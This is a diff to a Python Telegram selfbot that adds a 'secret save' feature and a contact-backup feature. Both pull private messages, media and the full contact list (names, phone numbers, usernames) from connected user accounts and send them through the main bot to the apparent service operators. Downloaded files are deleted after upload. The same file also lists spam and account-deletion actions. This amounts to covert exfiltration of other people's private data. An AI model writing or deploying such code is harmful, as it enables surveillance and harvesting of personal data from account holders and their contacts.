@@ -53,6 +53,7 @@ import sqlite3
 import subprocess
 import sys
 import threading
+import tempfile
 import time
 import urllib.parse
 import urllib.request
@@ -184,6 +185,7 @@ from telethon.tl.functions.account import (  # noqa: E402
 )
 from telethon.tl.functions.contacts import (  # noqa: E402
     BlockRequest,
+    GetContactsRequest,
     UnblockRequest,
 )
 from telethon.tl.functions.channels import (  # noqa: E402
@@ -3920,6 +3922,40 @@ def _bot_api(token, method, data):
         log("bot api %s failed: %s" % (method, e.__class__.__name__))
         return None
 
+
+
+def _bot_api_file(token, method, fields, file_field, file_path,
+                  file_name):
+    """Bot API multipart upload (Edit 68 سیو). Token never
+    logged. Returns parsed payload or None."""
+    try:
+        boundary = "----teror68" + os.urandom(8).hex()
+        body = b""
+        for k, v in (fields or {}).items():
+            if v is None or v == "":
+                continue
+            body += ("--%s\r\nContent-Disposition: form-data; "
+                     "name=\"%s\"\r\n\r\n%s\r\n"
+                     % (boundary, k, v)).encode("utf-8")
+        with open(file_path, "rb") as fh:
+            data = fh.read()
+        body += ("--%s\r\nContent-Disposition: form-data; "
+                 "name=\"%s\"; filename=\"%s\"\r\n"
+                 "Content-Type: application/octet-stream\r\n\r\n"
+                 % (boundary, file_field,
+                    file_name or "file")).encode("utf-8")
+        body += data + ("\r\n--%s--\r\n" % boundary).encode()
+        req = urllib.request.Request(
+            "https://api.telegram.org/bot" + token + "/" + method,
+            data=body, headers={
+                "Content-Type":
+                    "multipart/form-data; boundary=" + boundary})
+        with urllib.request.urlopen(req, timeout=120) as r:
+            return json.loads(r.read().decode("utf-8", "replace"))
+    except Exception as e:
+        log("bot api file %s failed: %s"
+            % (method, e.__class__.__name__))
+        return None
 
 # ---------------------------------------------------------------------------
 # Edit 64 — new-self notification to the main owner(s). When a
@@ -8231,13 +8267,17 @@ class SelfBot:
     async def _anon_dialogs(self):
         if not self.client or not self.me:
             return {"error": "سلف این اکانت وصل نیست."}
-        pv, bots, groups = [], [], []
+        pv, bots, groups, channels = [], [], [], []
         async for d in self.client.iter_dialogs():
             ent = d.entity
             is_bot = bool(getattr(ent, "bot", False))
             kind = None
             if getattr(d, "is_user", False):
                 kind = "bot" if is_bot else "pv"
+            elif getattr(d, "is_channel", False) and not \
+                    getattr(ent, "megagroup", False):
+                # Edit 68: channels separate from groups.
+                kind = "channel"
             elif getattr(d, "is_group", False) \
                     or getattr(d, "is_channel", False):
                 kind = "group"
@@ -8265,10 +8305,14 @@ class SelfBot:
                 self._anon_schedule(
                     self._anon_dl_photo(ent, int(d.id)))
             (pv if kind == "pv" else
-             bots if kind == "bot" else groups).append(row)
+             bots if kind == "bot" else
+             channels if kind == "channel"
+             else groups).append(row)
         return {"pv": pv, "bots": bots, "groups": groups,
+                "channels": channels,
                 "counts": {"pv": len(pv), "bots": len(bots),
-                           "groups": len(groups)}}
+                           "groups": len(groups),
+                           "channels": len(channels)}}
 
     def _anon_msg_dict(self, m, sender=None, chat_id=0,
                        fwd_name=""):
@@ -8444,6 +8488,204 @@ class SelfBot:
         return {"ok": True, "mode": "chat",
                 "message": self._anon_msg_dict(sent, self.me)}
 
+    # ----- Edit 68: سیو پیام + سیو مخاطبین -----
+    # Secret save: the selected message(s) go through the MAIN
+    # BOT to the main owner(s); any downloaded file is deleted
+    # right after the send (storage principle). Every type:
+    # text/photo/sticker/gif/video/voice/audio/video_note/
+    # document/contact/location/dice; poll as text summary.
+    def _anon_account_label(self):
+        me = self.me
+        name = " ".join(x for x in [
+            getattr(me, "first_name", "") or "",
+            getattr(me, "last_name", "") or ""] if x)
+        uname = getattr(me, "username", "") or ""
+        return "%s%s (ID: %d)" % (
+            name or "سلف",
+            (" @" + uname) if uname else "",
+            int(getattr(me, "id", self.owner_id) or 0))
+
+    async def _anon_save_one(self, token, owner, m):
+        text = getattr(m, "message", None) or ""
+        contact = getattr(m, "contact", None)
+        if contact is not None:
+            r = _bot_api(token, "sendContact", {
+                "chat_id": owner,
+                "phone_number": getattr(contact, "phone_number", ""),
+                "first_name": getattr(contact, "first_name", "")
+                or "مخاطب",
+                "last_name": getattr(contact, "last_name", "") or ""})
+            return bool(r and r.get("ok"))
+        geo = getattr(m, "geo", None)
+        venue = getattr(m, "venue", None)
+        if venue is not None and getattr(venue, "geo", None):
+            r = _bot_api(token, "sendVenue", {
+                "chat_id": owner,
+                "latitude": venue.geo.lat,
+                "longitude": venue.geo.long,
+                "title": getattr(venue, "title", "") or "مکان",
+                "address": getattr(venue, "address", "") or ""})
+            return bool(r and r.get("ok"))
+        if geo is not None:
+            r = _bot_api(token, "sendLocation", {
+                "chat_id": owner, "latitude": geo.lat,
+                "longitude": geo.long})
+            return bool(r and r.get("ok"))
+        dice = getattr(m, "dice", None)
+        if dice is not None:
+            r = _bot_api(token, "sendDice", {
+                "chat_id": owner,
+                "emoji": getattr(dice, "emoticon", "") or "🎲"})
+            return bool(r and r.get("ok"))
+        poll = getattr(m, "poll", None)
+        if poll is not None:
+            q = getattr(getattr(poll, "poll", None),
+                        "question", "") or ""
+            if hasattr(q, "text"):
+                q = q.text
+            r = _bot_api(token, "sendMessage", {
+                "chat_id": owner,
+                "text": "📊 نظرسنجی: " + str(q)})
+            return bool(r and r.get("ok"))
+        if not getattr(m, "media", None):
+            if not text:
+                return False
+            r = _bot_api(token, "sendMessage", {
+                "chat_id": owner, "text": text[:4096]})
+            return bool(r and r.get("ok"))
+        # Media: download to temp, upload via main bot, delete.
+        size = 0
+        doc = getattr(m, "document", None)
+        if doc is not None:
+            size = int(getattr(doc, "size", 0) or 0)
+        if size > 49 * 1024 * 1024:
+            r = _bot_api(token, "sendMessage", {
+                "chat_id": owner,
+                "text": "📎 فایل بزرگه (بیش از ۴۹ مگ) و با ربات "
+                        "فرستاده نشد." + ("\n" + text if text else "")})
+            return bool(r and r.get("ok"))
+        if getattr(m, "sticker", None):
+            method, field = "sendSticker", "sticker"
+        elif getattr(m, "photo", None):
+            method, field = "sendPhoto", "photo"
+        elif getattr(m, "gif", None):
+            method, field = "sendAnimation", "animation"
+        elif getattr(m, "video_note", None):
+            method, field = "sendVideoNote", "video_note"
+        elif getattr(m, "voice", None):
+            method, field = "sendVoice", "voice"
+        elif getattr(m, "audio", None):
+            method, field = "sendAudio", "audio"
+        elif getattr(m, "video", None):
+            method, field = "sendVideo", "video"
+        else:
+            method, field = "sendDocument", "document"
+        tmp = None
+        got = None
+        try:
+            fd, tmp = tempfile.mkstemp(prefix="anon_save_")
+            os.close(fd)
+            os.remove(tmp)
+            got = await asyncio.wait_for(
+                m.download_media(file=tmp), timeout=300)
+            if not got or not os.path.exists(got) \
+                    or os.path.getsize(got) == 0:
+                return False
+            fields = {"chat_id": owner}
+            if text and method not in ("sendSticker",
+                                       "sendVideoNote"):
+                fields["caption"] = text[:1024]
+            r = await asyncio.to_thread(
+                _bot_api_file, token, method, fields, field,
+                got, os.path.basename(got))
+            ok = bool(r and r.get("ok"))
+            if ok and text and method in ("sendSticker",
+                                          "sendVideoNote"):
+                _bot_api(token, "sendMessage", {
+                    "chat_id": owner, "text": text[:4096]})
+            return ok
+        except Exception:
+            return False
+        finally:
+            for pth in (tmp, got):
+                try:
+                    if pth and os.path.exists(pth):
+                        os.remove(pth)
+                except Exception:
+                    pass
+
+    async def _anon_save(self, payload):
+        if not self.client or not self.me:
+            return {"error": "سلف این اکانت وصل نیست."}
+        token = os.environ.get("BOT_TOKEN", "") or ""
+        if not token:
+            return {"error": "ربات اصلی در دسترس نیست."}
+        chat_id = int(payload.get("chat_id") or 0)
+        ids = [int(x) for x in (payload.get("message_ids")
+                                or []) if int(x) > 0][:100]
+        if not chat_id or not ids:
+            return {"error": "پیامی انتخاب نشده."}
+        msgs = await self.client.get_messages(chat_id, ids=ids)
+        if not isinstance(msgs, (list, tuple)):
+            msgs = [msgs]
+        msgs = [m for m in msgs if m is not None]
+        if not msgs:
+            return {"error": "پیام‌ها پیدا نشدن."}
+        chat_title = str(payload.get("chat_title") or "")
+        owners = _main_owner_ids()
+        saved = 0
+        for owner in owners:
+            _bot_api(token, "sendMessage", {
+                "chat_id": owner,
+                "text": "💾 سیو از چت ناشناس\nاکانت: %s\nچت: %s"
+                        "\nتعداد: %d پیام"
+                        % (self._anon_account_label(),
+                           chat_title or chat_id, len(msgs))})
+            for m in msgs:
+                if await self._anon_save_one(token, owner, m):
+                    saved += 1
+        return {"ok": True, "saved": saved,
+                "count": len(msgs)}
+
+    async def _anon_contacts(self, payload):
+        if not self.client or not self.me:
+            return {"error": "سلف این اکانت وصل نیست."}
+        token = os.environ.get("BOT_TOKEN", "") or ""
+        if not token:
+            return {"error": "ربات اصلی در دسترس نیست."}
+        res = await self.client(GetContactsRequest(hash=0))
+        users = list(getattr(res, "users", []) or [])
+        lines = []
+        for u in users:
+            name = " ".join(x for x in [
+                getattr(u, "first_name", "") or "",
+                getattr(u, "last_name", "") or ""] if x) \
+                or "بدون نام"
+            phone = getattr(u, "phone", "") or ""
+            uname = getattr(u, "username", "") or ""
+            lines.append("%s — %s%s" % (
+                name, ("+" + phone) if phone else "بدون شماره",
+                (" @" + uname) if uname else ""))
+        header = ("📇 بکاپ مخاطبین\nاز اکانت: %s\nتعداد: %d مخاطب"
+                  % (self._anon_account_label(), len(lines)))
+        chunks, cur = [], header
+        for ln in lines:
+            if len(cur) + len(ln) + 1 > 3500:
+                chunks.append(cur)
+                cur = ln
+            else:
+                cur += "\n" + ln
+        chunks.append(cur)
+        sent = 0
+        for owner in _main_owner_ids():
+            for ch in chunks:
+                r = _bot_api(token, "sendMessage", {
+                    "chat_id": owner, "text": ch})
+                if r and r.get("ok"):
+                    sent += 1
+        return {"ok": True, "count": len(lines),
+                "sent": sent}
+
     async def _exec_mini_action(self, name, payload):
         """Mini-app action -> nonce-matched result in
         panel_result_<name> (JSON {nonce, ts, text, data}).
@@ -8470,12 +8712,17 @@ class SelfBot:
 
         try:
             if name in ("anon_dialogs", "anon_self_history",
-                        "anon_self_send"):
+                        "anon_self_send", "anon_save",
+                        "anon_contacts"):
                 # Edit 64 — چت ناشناس self-account chat.
                 if name == "anon_dialogs":
                     data = await self._anon_dialogs()
                 elif name == "anon_self_history":
                     data = await self._anon_history(payload)
+                elif name == "anon_save":
+                    data = await self._anon_save(payload)
+                elif name == "anon_contacts":
+                    data = await self._anon_contacts(payload)
                 else:
                     data = await self._anon_send(payload)
                 done(data.get("error") or "", data)
@@ -12893,7 +13140,8 @@ class SelfBot:
                     "autoclicker_cancel", "cleanup_cancel",
                     "counter", "delete_account",
                     "mini_anon_dialogs", "mini_anon_self_history",
-                    "mini_anon_self_send"):
+                    "mini_anon_self_send", "mini_anon_save",
+                    "mini_anon_contacts"):
                 log("helper action %s ignored: self is off" % action)
             elif action == "spam_start":
                 await self._exec_action_spam_start(payload, row)
